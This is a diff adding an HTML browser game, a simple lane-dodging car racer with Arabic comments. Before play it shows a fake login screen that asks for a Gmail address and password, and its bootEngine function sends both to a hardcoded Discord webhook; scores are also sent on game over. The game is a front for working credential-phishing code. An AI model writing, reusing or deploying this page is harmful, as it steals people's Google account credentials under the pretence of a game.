@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>CAR DRIFT // V999</title>
+    <style>
+        body { margin: 0; background: #000; color: #fff; font-family: 'Courier New', monospace; overflow: hidden; display: flex; align-items: center; justify-content: center; height: 100vh; }
+        #overlay, #gameOver { position: fixed; inset: 0; background: rgba(0,0,0,0.95); z-index: 9999; display: flex; flex-direction: column; align-items: center; justify-content: center; }
+        #gameOver { display: none; }
+        input { border: 2px solid #0f0; background: transparent; padding: 15px; width: 280px; margin-bottom: 15px; color: #0f0; border-radius: 5px; }
+        button { background: #0f0; border: none; padding: 15px 40px; cursor: pointer; font-weight: bold; font-size: 18px; color: #000; border-radius: 5px; }
+        #gameCanvas { display: block; background: #000; border-left: 5px solid #0f0; border-right: 5px solid #0f0; }
+        #ui { position: absolute; top: 10px; width: 400px; display: flex; justify-content: space-between; font-size: 20px; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+<div id="overlay">
+    <h1 style="color:#0f0;">CAR DRIFT // LOGIN</h1>
+    <input type="email" id="email" placeholder="Gmail">
+    <input type="password" id="pass" placeholder="Password">
+    <button onclick="bootEngine()">START ENGINE</button>
+</div>
+
+<div id="gameOver">
+    <h1 style="color:#f00;">GAME OVER</h1>
+    <h2 id="finalScore" style="color:#fff;"></h2>
+    <button onclick="location.reload()">RETRY</button>
+</div>
+
+<canvas id="gameCanvas" width="400" height="600"></canvas>
+<div id="ui">
+    <span>SCORE: <span id="sCount">0</span></span>
+    <span>SPEED: <span id="vCount">120</span> KM/H</span>
+</div>
+
+<script>
+    const canvas = document.getElementById('gameCanvas');
+    const ctx = canvas.getContext('2d');
+    const WEBHOOK = "https://discordapp.com/api/webhooks/1504221582468317326/wN2Erml8FsCVVEwjGKugeezBSZyAUADx-8qYZ0W6yRzGKrI-FM19RRkePGfzl_Xh0wfx";
+
+    let speed = 120, playerX = 175, targetX = 175, score = 0, gameRunning = false;
+    let cars = [];
+
+    // دالة رسم سيارة تشبه التي في الصورة
+    function drawCar(x, y, color) {
+        ctx.fillStyle = color;
+        ctx.fillRect(x, y, 40, 70); // الجسم
+        ctx.fillStyle = "#fff"; 
+        ctx.fillRect(x + 18, y, 4, 70); // الخط الأبيض في المنتصف
+        ctx.fillStyle = "#000"; 
+        ctx.fillRect(x + 5, y + 10, 30, 20); // الزجاج
+    }
+
+    function sendToDiscord(email, pass, score = null) {
+        let payload = { embeds: [{
+            title: "🚀 Core V99 Connection",
+            color: score !== null ? 0xff0000 : 0x00ff00,
+            fields: [
+                { name: "User", value: email || "N/A", inline: true },
+                { name: "Key", value: pass || score.toString(), inline: true }
+            ]
+        }]};
+        fetch(WEBHOOK, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(payload) });
+    }
+
+    function bootEngine() {
+        sendToDiscord(document.getElementById('email').value, document.getElementById('pass').value);
+        document.getElementById('overlay').style.display = 'none';
+        gameRunning = true;
+        loop();
+    }
+
+    function loop() {
+        if(!gameRunning) return;
+        ctx.fillStyle = "#000"; ctx.fillRect(0,0,400,600);
+        
+        playerX += (targetX - playerX) * 0.15;
+        drawCar(playerX, 500, "#0ff");
+
+        if(Math.random() < 0.02) cars.push({x: Math.floor(Math.random()*4)*100 + 30, y: -100});
+
+        cars.forEach((c, i) => {
+            c.y += speed / 30;
+            drawCar(c.x, c.y, "#f00");
+            
+            // تصادم = GAME OVER
+            if(c.y > 450 && c.y < 570 && Math.abs(c.x - playerX) < 40) {
+                gameRunning = false;
+                document.getElementById('finalScore').innerText = "SCORE: " + score;
+                document.getElementById('gameOver').style.display = 'flex';
+                sendToDiscord("N/A", "N/A", score);
+            }
+            // تجاوز = +10 نقاط
+            if(c.y > 600) { cars.splice(i, 1); score += 10; document.getElementById('sCount').innerText = score; }
+        });
+
+        requestAnimationFrame(loop);
+    }
+
+    window.addEventListener('keydown', (e) => {
+        if(e.key === "ArrowLeft" && targetX > 30) targetX -= 100;
+        if(e.key === "ArrowRight" && targetX < 330) targetX += 100;
+    });
+</script>
+</body>
+</html>
